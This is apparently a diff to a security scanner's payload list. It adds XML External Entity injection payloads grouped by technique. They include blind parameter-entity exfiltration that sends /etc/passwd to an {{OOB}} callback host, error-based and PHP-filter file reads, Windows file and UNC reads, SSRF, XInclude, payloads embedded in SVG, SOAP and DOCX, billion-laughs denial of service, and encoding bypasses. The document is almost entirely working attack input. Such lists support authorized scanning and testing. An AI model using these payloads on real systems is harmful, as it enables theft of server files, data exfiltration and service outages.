@@ -191,3 +191,43 @@
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe "xxe_test">]><foo>&xxe;</foo>
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://{{OOB}}/xxe_probe">]><foo>&xxe;</foo>
 <?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://{{OOB}}/xxe_probe_param">%xxe;]><foo/>
+
+# ── PARAMETER ENTITY (blind OOB exfil via external DTD) ──
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://{{OOB}}/evil.dtd"> %xxe;]><foo>x</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % d SYSTEM "http://{{OOB}}/x.dtd"> %d;]><r/>
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % p1 SYSTEM "file:///etc/passwd"><!ENTITY % p2 "<!ENTITY e SYSTEM 'http://{{OOB}}/?x=%p1;'>">%p2;]><r>&e;</r>
+
+# ── ERROR-BASED FILE READ (parameter entity in error) ──
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % f SYSTEM "file:///etc/passwd"><!ENTITY % e "<!ENTITY x SYSTEM 'file:///nonexistent/%f;'>">%e;]><r>&x;</r>
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/x.dtd">%local_dtd;]><r/>
+
+# ── PHP FILTER WRAPPER (base64 source exfil) ──
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">]><foo>&xxe;</foo>
+
+# ── WINDOWS FILE READ ──
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/system32/drivers/etc/hosts">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "\\\\{{OOB}}\\share">]><foo>&xxe;</foo>
+
+# ── SSRF VIA XXE (cloud metadata) ──
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://{{OOB}}/ssrf">]><foo>&xxe;</foo>
+
+# ── XINCLUDE (no DOCTYPE required) ──
+<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="http://{{OOB}}/x"/></foo>
+
+# ── SVG-EMBEDDED XXE (upload) ──
+<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
+<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY % x SYSTEM "http://{{OOB}}/x.dtd">%x;]><svg/>
+
+# ── SOAP / DOCX / XLSX EMBEDDED ──
+<soap:Body><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo></soap:Body>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><Relationships><Relationship Target="&xxe;"/></Relationships>
+
+# ── BILLION LAUGHS / DoS ──
+<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">]><lolz>&lol3;</lolz>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY a "aaaaaaaaaa"><!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">]><foo>&b;</foo>
+
+# ── ENCODING BYPASS (UTF-16 / UTF-7) ──
+<?xml version="1.0" encoding="UTF-16"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+<?xml version="1.0" encoding="UTF-7"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
